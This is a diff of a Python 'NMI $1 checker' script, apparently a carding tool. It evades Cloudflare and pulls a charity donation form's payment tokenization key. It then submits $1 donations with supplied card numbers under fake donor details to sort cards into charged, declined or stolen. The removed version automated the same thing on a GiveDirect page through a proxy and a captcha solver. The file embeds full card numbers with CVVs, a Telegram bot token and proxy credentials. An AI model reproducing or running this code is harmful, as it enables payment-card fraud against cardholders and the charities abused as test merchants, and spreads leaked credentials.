@@ -1,302 +1,361 @@
-import asyncio
+#!/usr/bin/env python3
+# NMI Gateway Checker - Railway Ready
+# Uses curl_cffi to bypass Cloudflare
+
+import json
+import re
+import random
+import sys
 import os
 import time
-from patchright.async_api import async_playwright
-from playwright_captcha import CaptchaType, ClickSolver, FrameworkType
-from telegram import Update
-from telegram.ext import Application, CommandHandler, ContextTypes
+import uuid
+import threading
+from datetime import datetime
+import urllib3
 
-BOT_TOKEN = '7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80'
-ADMIN_ID = 6843321125
+from curl_cffi import requests as cffi_requests
 
-DONATE_URL = "https://donate.givedirect.org/?cid=16058"
-CARD_NUMBER = "5104040287872188"
-CARD_EXPIRY = "12/27"
-CARD_CVV = "951"
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
-# الـ Proxy الأمريكي السكني (Windstream)
-PROXY_HOST = "175.29.135.7"
-PROXY_PORT = "5433"
-PROXY_USER = "5K05CT880J2D"
-PROXY_PASS = "VE1MSDRGFDZB"
+# ═══════════════════════════════════════════════════════════════════
+# CONFIG
+# ═══════════════════════════════════════════════════════════════════
 
-CUSTOMER = {
-    "first_name": "Wafa",
-    "last_name": "Bro",
-    "email": "wafabro65@gmail.com",
-    "address": "W245",
-    "city": "California",
-    "zip": "90011",
-    "phone": "(201) 364-4558",
-    "state": "CA",
-    "country": "USA",
+CONFIG = {
+    'tokenization_key': '98AJnu-5CTm82-47pvVK-ePr2Nt',
+    'org_id': 'eb1b9c87-fa91-4b36-b62b-778b6dd25bfb',
+    'form_id': 'd80519dd-94d6-4839-a78f-aa6abd08414f',
+    'form_name': 'Program Fee Payments',
+    'form_version': 1739306579558,
+    'org_name': 'BookSpring',
+    'form_url': 'https://form-renderer-app.donorperfect.io/give/bookspring/program-fee-payments',
+    'last_refresh': 0,
 }
 
-async def send_error_to_admin(bot, error_text, screenshot_path=None):
+UA = 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36'
+LOCK = threading.Lock()
+REFRESH_INTERVAL = 300
+
+# ═══════════════════════════════════════════════════════════════════
+# SESSION (curl_cffi)
+# ═══════════════════════════════════════════════════════════════════
+
+def create_session():
+    session = cffi_requests.Session(impersonate="chrome124")
+    session.headers.update({
+        'User-Agent': UA,
+        'Accept-Language': 'en-US,en;q=0.9',
+    })
+    return session
+
+# ═══════════════════════════════════════════════════════════════════
+# REFRESH
+# ═══════════════════════════════════════════════════════════════════
+
+def full_refresh():
     try:
-        await bot.send_message(
-            chat_id=ADMIN_ID,
-            text=f"❌ <b>Error Occurred</b>\n\n<code>{error_text[:1000]}</code>",
-            parse_mode='HTML'
+        session = create_session()
+        r = session.get(CONFIG['form_url'], timeout=20, verify=False)
+        html = r.text
+        org_match = re.search(r'"organizationId"\s*:\s*"([a-f0-9-]+)"', html)
+        if org_match: CONFIG['org_id'] = org_match.group(1)
+        form_id_match = re.search(r'"formId"\s*:\s*"([a-f0-9-]+)"', html)
+        if form_id_match: CONFIG['form_id'] = form_id_match.group(1)
+        form_name_match = re.search(r'"formName"\s*:\s*"([^"]+)"', html)
+        if form_name_match: CONFIG['form_name'] = form_name_match.group(1)
+        form_ver_match = re.search(r'"version"\s*:\s*(\d+)', html)
+        if form_ver_match: CONFIG['form_version'] = int(form_ver_match.group(1))
+        org_name_match = re.search(r'"organizationName"\s*:\s*"([^"]+)"', html)
+        if org_name_match: CONFIG['org_name'] = org_name_match.group(1)
+    except:
+        pass
+    try:
+        session = create_session()
+        gw = session.get(
+            f'https://form-renderer-api.donorperfect.io/api/gateway/organization/{CONFIG["org_id"]}',
+            timeout=15, verify=False
         )
-        if screenshot_path and os.path.exists(screenshot_path):
-            with open(screenshot_path, 'rb') as photo:
-                await bot.send_photo(chat_id=ADMIN_ID, photo=photo, caption="📸 Screenshot of Error")
-            os.remove(screenshot_path)
-    except Exception as e:
-        print(f"Failed to send error to admin: {e}")
+        gw_data = gw.json()
+        new_key = gw_data.get('value', '') or gw_data.get('tokenizationKey', '')
+        if new_key and isinstance(new_key, str):
+            CONFIG['tokenization_key'] = new_key
+    except:
+        pass
+    CONFIG['last_refresh'] = time.time()
 
-async def process_payment(bot, chat_id):
-    async with async_playwright() as p:
-        browser = None
-        page = None
+def ensure_fresh():
+    if time.time() - CONFIG['last_refresh'] > REFRESH_INTERVAL:
+        with LOCK:
+            if time.time() - CONFIG['last_refresh'] > REFRESH_INTERVAL:
+                full_refresh()
+
+# ═══════════════════════════════════════════════════════════════════
+# CLASSIFY & PARSE
+# ═══════════════════════════════════════════════════════════════════
+
+def classify_error(msg):
+    msg_lower = str(msg).lower()
+    codes = {
+        'insufficient': 'INSUFFICIENT_FUNDS', 'cvv': 'CVV_FAILURE', 'cvc': 'CVV_FAILURE',
+        'security code': 'CVV_FAILURE', 'expired': 'EXPIRED_CARD', 'invalid card': 'INVALID_CARD',
+        'invalid number': 'INVALID_CARD', 'do not honor': 'DO_NOT_HONOR', 'fraud': 'SUSPECTED_FRAUD',
+        'stolen': 'LOST_OR_STOLEN', 'lost': 'LOST_OR_STOLEN', 'pickup': 'PICKUP_CARD',
+        'limit': 'EXCEED_LIMIT', 'exceed': 'EXCEED_LIMIT', 'not permitted': 'TRANSACTION_NOT_PERMITTED',
+        'closed': 'ACCOUNT_BLOCKED', 'blocked': 'ACCOUNT_BLOCKED', 'validation': 'VALIDATION_ERROR',
+        'decline': 'DECLINED', 'declined': 'DECLINED',
+    }
+    for pattern, code in codes.items():
+        if pattern in msg_lower:
+            return f'Declined | {code} | {msg}'
+    return f'Declined | {msg}'
+
+def parse_response(resp):
+    status_code = resp.status_code
+    text = resp.text
+    if status_code == 200:
         try:
-            await bot.send_message(chat_id, f"🌐 Starting browser with proxy {PROXY_HOST}:{PROXY_PORT}...")
-            
-            browser = await p.chromium.launch(
-                headless=True,
-                proxy={
-                    "server": f"http://{PROXY_HOST}:{PROXY_PORT}",
-                    "username": PROXY_USER,
-                    "password": PROXY_PASS,
-                },
-                args=[
-                    "--disable-blink-features=AutomationControlled",
-                    "--no-sandbox",
-                    "--disable-dev-shm-usage",
-                ]
-            )
-            
-            context = await browser.new_context(
-                user_agent="Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36",
-                viewport={"width": 412, "height": 915},
-                locale="en-US",
-                ignore_https_errors=True,
-            )
-            page = await context.new_page()
-
-            # 1. فتح الصفحة وحل Cloudflare
-            await bot.send_message(chat_id, "🌐 Opening donation page (via proxy)...")
-            
-            try:
-                async with ClickSolver(framework=FrameworkType.PATCHRIGHT, page=page) as solver:
-                    await page.goto(DONATE_URL, wait_until="domcontentloaded", timeout=120000)
-                    await bot.send_message(chat_id, "🛡️ Solving Cloudflare...")
-                    try:
-                        await solver.solve_captcha(
-                            captcha_container=page,
-                            captcha_type=CaptchaType.CLOUDFLARE_TURNSTILE
-                        )
-                        await bot.send_message(chat_id, "✅ Cloudflare solved!")
-                    except Exception as e:
-                        await bot.send_message(chat_id, f"⚠️ Cloudflare failed: {e}")
-            except Exception as e:
-                await bot.send_message(chat_id, f"❌ Failed to open page: {e}")
-                try:
-                    await page.screenshot(path="goto_error.png", full_page=True)
-                except:
-                    pass
-                raise
-
-            await bot.send_message(chat_id, "⏳ Waiting for page to settle...")
-            await page.wait_for_timeout(5000)
-
-            # 2. ملء الفورم
-            await bot.send_message(chat_id, "📝 Filling form...")
-            
-            try:
-                await page.locator('input[name="firstname"]').first.fill(CUSTOMER["first_name"], timeout=10000)
-                await page.locator('input[name="lastname"]').first.fill(CUSTOMER["last_name"], timeout=10000)
-                await page.locator('input[name="email"]').first.fill(CUSTOMER["email"], timeout=10000)
-                await page.locator('input[name="phone"]').first.fill(CUSTOMER["phone"], timeout=10000)
-                await page.locator('input[name="add1"]').first.fill(CUSTOMER["address"], timeout=10000)
-                await page.locator('input[name="city"]').first.fill(CUSTOMER["city"], timeout=10000)
-                await page.locator('input[name="zip"]').first.fill(CUSTOMER["zip"], timeout=10000)
-                
-                try:
-                    await page.locator('select[name="country"]').first.select_option(label="United States", timeout=10000)
-                except:
-                    pass
-                
-                try:
-                    await page.locator('select[name="state"]').first.select_option("CA", timeout=10000)
-                except:
-                    pass
-
-                await bot.send_message(chat_id, "✅ Form filled completely")
-            except Exception as e:
-                await bot.send_message(chat_id, f"⚠️ Form fill error: {e}")
-                raise
-
-            # 3. اختيار "Credit Card"
-            await bot.send_message(chat_id, "💳 Selecting Credit Card...")
-            try:
-                credit_card_div = page.locator('div.payment-method-button-label:has-text("Credit Card")').first
-                if await credit_card_div.count() > 0:
-                    await credit_card_div.click(timeout=10000)
-                    await bot.send_message(chat_id, "✅ Credit Card clicked")
-                else:
-                    await page.locator('text="Credit Card"').first.click(timeout=10000)
-                    await bot.send_message(chat_id, "✅ Credit Card text clicked")
-            except Exception as e:
-                await bot.send_message(chat_id, f"⚠️ Credit Card click failed: {e}, trying JS...")
-                await page.evaluate("""
-                    const divs = document.querySelectorAll('div.payment-method-button-label, label, div');
-                    for (let d of divs) {
-                        if (d.textContent.trim() === 'Credit Card') {
-                            d.click();
-                            d.dispatchEvent(new MouseEvent('click', { bubbles: true }));
-                            break;
-                        }
-                    }
-                """)
-                await bot.send_message(chat_id, "✅ Credit Card clicked via JS")
-
-            # 4. استنى شوية
-            await bot.send_message(chat_id, "⏳ Waiting for PayFields to load...")
-            await page.wait_for_timeout(8000)
-
-            # 5. دور على الـ iframe
-            await bot.send_message(chat_id, "🔍 Looking for PayFields iframe...")
-            payfields_frame = None
-            for i in range(60):
-                for frame in page.frames:
-                    if "payrix" in frame.url.lower() or "payfields" in frame.url.lower():
-                        payfields_frame = frame
-                        break
-                if payfields_frame:
-                    await bot.send_message(chat_id, f"✅ PayFields iframe found after {i+1}s")
-                    break
-                await page.wait_for_timeout(1000)
-            
-            if not payfields_frame:
-                await bot.send_message(chat_id, "⚠️ No PayFields iframe, checking main page...")
-                await page.screenshot(path="no_iframe.png", full_page=True)
-                raise Exception("PayFields iframe not found after 60 seconds")
-
-            # 6. املأ الكارت جوه الـ iframe
-            await bot.send_message(chat_id, "💳 Filling card in iframe...")
-            
-            try:
-                card_number_input = payfields_frame.locator('#number').first
-                await card_number_input.wait_for(state='visible', timeout=15000)
-                await card_number_input.click()
-                await page.keyboard.type(CARD_NUMBER, delay=50)
-                await page.wait_for_timeout(500)
-                
-                expiry_input = payfields_frame.locator('#expiration').first
-                await expiry_input.click()
-                await page.keyboard.type(CARD_EXPIRY.replace("/", ""), delay=50)
-                await page.wait_for_timeout(500)
-                
-                cvv_input = payfields_frame.locator('#cvv').first
-                await cvv_input.click()
-                await page.keyboard.type(CARD_CVV, delay=50)
-                await page.wait_for_timeout(500)
-                
-                await bot.send_message(chat_id, "✅ Card filled successfully")
-            except Exception as e:
-                await bot.send_message(chat_id, f"❌ Error filling card: {e}")
-                await page.screenshot(path="card_error.png", full_page=True)
-                raise
-
-            await page.wait_for_timeout(3000)
-
-            # 7. الضغط على Submit
-            await bot.send_message(chat_id, "🚀 Clicking Submit...")
-            submit_btn = page.locator('button:has-text("Submit"), input[type="submit"], button[type="submit"], #submit').first
-            if await submit_btn.count() > 0:
-                await submit_btn.click()
-                await bot.send_message(chat_id, "✅ Submit clicked")
+            data = resp.json()
+            if data.get('success') is True:
+                return 'Charged | Donation succeeded'
+            elif data.get('failure') is True or data.get('success') is False:
+                err_obj = data.get('error', {})
+                if isinstance(err_obj, dict):
+                    details = err_obj.get('details', {})
+                    if isinstance(details, dict):
+                        detail_msgs = list(details.values())
+                        if detail_msgs:
+                            return classify_error(detail_msgs[0])
+                    err_msg = err_obj.get('message', '')
+                    if err_msg:
+                        return classify_error(err_msg)
+                    return classify_error(json.dumps(err_obj)[:150])
+                return classify_error(str(err_obj)[:150])
+            elif 'confirmation' in str(data).lower():
+                conf = data.get('confirmationCode', data.get('confirmation', 'N/A'))
+                return f'Charged | Confirmation: {conf}'
             else:
-                await bot.send_message(chat_id, "❌ Submit button not found!")
-
-            # 8. انتظار الرد
-            await bot.send_message(chat_id, "⏳ Waiting for response...")
-            await page.wait_for_timeout(15000)
-
-            # 9. قراءة الرد
-            page_text = await page.inner_text("body")
-            
-            if "Insufficient funds" in page_text:
-                result = "❌ DECLINED - INSUFFICIENT FUNDS"
-            elif "Declined" in page_text:
-                result = "❌ DECLINED"
-            elif "Approved" in page_text or "Thank you" in page_text:
-                result = "✅ APPROVED"
-            elif "Connection Issue" in page_text:
-                result = "⚠️ CONNECTION ISSUE - Payment processor not responding"
+                return f'Charged | {json.dumps(data)[:150]}'
+        except:
+            if 'thank' in text.lower() or 'success' in text.lower():
+                return 'Charged | Donation succeeded'
+            return f'Response 200 | {text[:150]}'
+    elif status_code == 400:
+        try:
+            data = resp.json()
+            errors = data.get('errors', [])
+            if isinstance(errors, list) and errors:
+                err_msg = errors[0] if isinstance(errors[0], str) else json.dumps(errors[0])
+            elif isinstance(data.get('message'), str):
+                err_msg = data['message']
+            elif isinstance(data.get('title'), str):
+                err_msg = data['title']
             else:
-                result = "⚠️ UNKNOWN"
+                err_msg = json.dumps(data)[:150]
+            return classify_error(err_msg)
+        except:
+            return f'Error 400 | {text[:150]}'
+    elif status_code == 422:
+        try:
+            data = resp.json()
+            errors = data.get('errors', data.get('validationErrors', []))
+            if isinstance(errors, dict):
+                all_errs = []
+                for k, v in errors.items():
+                    if isinstance(v, list): all_errs.extend(v)
+                    else: all_errs.append(str(v))
+                err_msg = '; '.join(all_errs) if all_errs else json.dumps(data)[:150]
+            elif isinstance(errors, list) and errors:
+                err_msg = errors[0] if isinstance(errors[0], str) else json.dumps(errors[0])
+            else:
+                err_msg = json.dumps(data)[:150]
+            return classify_error(err_msg)
+        except:
+            return f'Validation Error | {text[:150]}'
+    else:
+        return f'HTTP {status_code} | {text[:150]}'
 
-            # 10. اسكرين شوت
-            screenshot_path = f"result_{int(time.time())}.png"
-            await page.screenshot(path=screenshot_path, full_page=True)
+# ═══════════════════════════════════════════════════════════════════
+# PROCESS
+# ═══════════════════════════════════════════════════════════════════
 
-            # 11. بعت النتيجة
-            await bot.send_message(
-                chat_id,
-                f"📊 <b>Result:</b> {result}\n\n"
-                f"📄 <b>Response:</b>\n<code>{page_text[:1500]}</code>",
-                parse_mode='HTML'
-            )
-            with open(screenshot_path, 'rb') as photo:
-                await bot.send_photo(chat_id=chat_id, photo=photo, caption="📸 Screenshot")
-            os.remove(screenshot_path)
+def process_nmi_card(ccx):
+    try:
+        ccx = ccx.strip()
+        parts = ccx.split('|')
+        if len(parts) < 4:
+            return {'status': 'ERROR', 'message': 'INVALID_FORMAT'}
+        
+        cc = parts[0].strip()
+        mm = parts[1].strip().zfill(2)
+        yy = parts[2].strip()
+        if len(yy) == 2: yy = '20' + yy
+        cvv = parts[3].strip()
+        ccexp_value = f'{mm}{yy[2:]}'
+        
+        print(f"\n  Card: {cc[:6]}...{cc[-4:]} | {mm}/{yy}\n")
+        
+        ensure_fresh()
+        tok_key = CONFIG['tokenization_key']
+        cart_id = str(uuid.uuid4())
+        
+        nmi_session = create_session()
+        
+        print("  [1/8] Creating token...", end=' ')
+        create_resp = nmi_session.post(
+            'https://secure.nmi.com/token/api/create',
+            headers={
+                'Accept': 'application/json',
+                'Content-Type': 'application/x-www-form-urlencoded',
+                'Origin': 'https://secure.nmi.com',
+                'Referer': 'https://secure.nmi.com/',
+            },
+            data=f'tokenizationKey={tok_key}&cartCorrelationId={cart_id}',
+            timeout=15, verify=False
+        )
+        try:
+            create_data = create_resp.json()
+        except:
+            print("❌"); return {'status': 'ERROR', 'message': 'Invalid JSON in token creation'}
+        token_id = create_data.get('token', '')
+        if not token_id:
+            print("❌"); return {'status': 'ERROR', 'message': 'Could not create token'}
+        print("✅")
+        
+        print("  [2/8] Saving card number...", end=' ')
+        nmi_session.post(
+            'https://secure.nmi.com/token/api/save_multipart_token',
+            headers={'Content-Type': 'application/json'},
+            json={'tokenizationKey': tok_key, 'cartCorrelationId': cart_id, 'tokenId': token_id,
+                  'data': [{'elementId': 'ccnumber', 'value': cc}]},
+            timeout=15, verify=False
+        )
+        print("✅")
+        
+        print("  [3/8] Saving expiry...", end=' ')
+        nmi_session.post(
+            'https://secure.nmi.com/token/api/save_multipart_token',
+            headers={'Content-Type': 'application/json'},
+            json={'tokenizationKey': tok_key, 'cartCorrelationId': cart_id, 'tokenId': token_id,
+                  'data': [{'elementId': 'ccexp', 'value': ccexp_value}]},
+            timeout=15, verify=False
+        )
+        print("✅")
+        
+        print("  [4/8] Saving CVV...", end=' ')
+        nmi_session.post(
+            'https://secure.nmi.com/token/api/save_multipart_token',
+            headers={'Content-Type': 'application/json'},
+            json={'tokenizationKey': tok_key, 'cartCorrelationId': cart_id, 'tokenId': token_id,
+                  'data': [{'elementId': 'cvv', 'value': cvv}]},
+            timeout=15, verify=False
+        )
+        print("✅")
+        
+        print("  [5/8] Token lookup...", end=' ')
+        lookup_resp = nmi_session.post(
+            'https://secure.nmi.com/token/api/lookup',
+            headers={'Content-Type': 'application/json'},
+            json={'tokenizationKey': tok_key, 'cartCorrelationId': cart_id, 'tokenId': token_id},
+            timeout=15, verify=False
+        )
+        try:
+            lookup_data = lookup_resp.json()
+        except:
+            print("❌"); return {'status': 'ERROR', 'message': 'Invalid JSON in lookup'}
+        card_info = lookup_data.get('card', {})
+        if not card_info.get('number'):
+            print("❌"); return {'status': 'ERROR', 'message': 'Token lookup failed'}
+        bin_num = card_info.get('bin', '')
+        card_type = card_info.get('type', '').upper()
+        card_cat = card_info.get('category', '').upper()
+        print(f"✅ ({card_type} {card_cat} BIN:{bin_num})")
+        
+        email = f'donor{random.randint(100, 999)}@gmail.com'
+        now_str = datetime.now().strftime('%Y-%m-%dT%H:%M:%S')
+        
+        print("  [6/8] Building payload...", end=' ')
+        submission_payload = {
+            'meta-data': {
+                'formId': CONFIG['form_id'],
+                'formVersion': CONFIG['form_version'],
+                'formName': CONFIG['form_name'],
+                'localDateTime': now_str,
+                'hiddenFields': [],
+                'organizationName': CONFIG['org_name'],
+                'organizationId': CONFIG['org_id'],
+            },
+            'data': {
+                'gift_amount': '1', 'gift_type': 'oneTime',
+                'first_name': 'John', 'last_name': 'Smith',
+                'email': email, 'address': '123 Main St',
+                'city': 'New York', 'state': 'NY', 'zip': '10001',
+                'country': 'US', 'phone': '', 'employer': '',
+                'payment_method': 'credit_card',
+            },
+            'payment-data': {
+                'card': card_info, 'token': token_id,
+                'cartCorrelationId': cart_id, 'check': lookup_data.get('check', {}),
+            },
+            'paypal-data': {},
+        }
+        print("✅")
+        
+        print("  [7/8] Submitting donation...", end=' ')
+        dp_session = create_session()
+        submit_resp = dp_session.post(
+            'https://form-renderer-api.donorperfect.io/api/FormSubmission',
+            headers={
+                'Accept': 'application/json, text/plain, */*',
+                'Content-Type': 'application/json',
+                'Origin': 'https://form-renderer-app.donorperfect.io',
+                'Referer': 'https://form-renderer-app.donorperfect.io/',
+            },
+            json=submission_payload, timeout=30, verify=False
+        )
+        print("✅")
+        
+        print("  [8/8] Processing result...")
+        raw_result = parse_response(submit_resp)
+        if "Charged" in raw_result:
+            return {'status': 'CHARGED', 'message': raw_result}
+        elif "Declined" in raw_result:
+            return {'status': 'DECLINED', 'message': raw_result}
+        else:
+            return {'status': 'ERROR', 'message': raw_result}
+    
+    except Exception as e:
+        return {'status': 'ERROR', 'message': f'Exception: {str(e)[:150]}'}
 
-        except Exception as e:
-            error_msg = str(e)
-            print(f"❌ Error: {error_msg}")
-            
-            screenshot_path = None
-            if page:
-                try:
-                    screenshot_path = f"error_{int(time.time())}.png"
-                    await page.screenshot(path=screenshot_path, full_page=True)
-                except:
-                    pass
-            
-            await send_error_to_admin(bot, error_msg, screenshot_path)
-            
-            try:
-                await bot.send_message(
-                    chat_id,
-                    f"❌ <b>Operation Failed</b>\n\n<code>{error_msg[:500]}</code>",
-                    parse_mode='HTML'
-                )
-            except:
-                pass
-        finally:
-            if browser:
-                await browser.close()
+# ═══════════════════════════════════════════════════════════════════
+# RAILWAY ENTRY POINT (test cards directly)
+# ═══════════════════════════════════════════════════════════════════
 
-async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    await update.message.reply_text(
-        f"👋 Welcome!\n\n"
-        f"🚀 Use /gd to run a test payment on GiveDirect.\n"
-        f"💰 Amount: $5.00\n"
-        f"💳 Card: {CARD_NUMBER[:6]}****",
-        parse_mode='HTML'
-    )
-
-async def gd_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    await update.message.reply_text(
-        "🚀 Starting GiveDirect test with residential proxy...\n⏱️ This will take about 60 seconds.",
-        parse_mode='HTML'
-    )
-    await process_payment(context.bot, update.effective_chat.id)
-
-async def error_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    if context.error:
-        await send_error_to_admin(context.bot, str(context.error))
-
-def main():
-    app = Application.builder().token(BOT_TOKEN).build()
-    app.add_handler(CommandHandler("start", start))
-    app.add_handler(CommandHandler("gd", gd_command))
-    app.add_error_handler(error_handler)
-    print("🚀 Bot is running with residential proxy...")
-    app.run_polling(drop_pending_updates=True)
-
-if __name__ == "__main__":
-    main()
+if __name__ == '__main__':
+    print("  \033[96m\033[1mNMI $1 CHECKER - RAILWAY\033[0m")
+    print("  \033[90m───────────────\033[0m\n")
+    print("  Merchant: (SafeSave)\n")
+    print("  Testing cards:\n")
+    
+    # تشغيل الـ refresh
+    full_refresh()
+    
+    # الكارتين اللي عايز نختبرهم
+    test_cards = [
+        "5204165826860599|12|2026|412",
+        "4538263903473038|05|2028|710",
+    ]
+    
+    for i, card in enumerate(test_cards, 1):
+        print(f"\n{'═' * 50}")
+        print(f"[{i}/{len(test_cards)}] {card}")
+        print("═" * 50)
+        
+        result = process_nmi_card(card)
+        
+        icon = {'CHARGED': '✅', 'DECLINED': '❌', 'ERROR': '⚠️'}.get(result['status'], '❌')
+        print(f'\n  {icon} [{result["status"]}]')
+        print(f'  📝 {result["message"]}')
+        print()
+        time.sleep(2)
+    
+    print("\n✅ Done! Check the results above.")
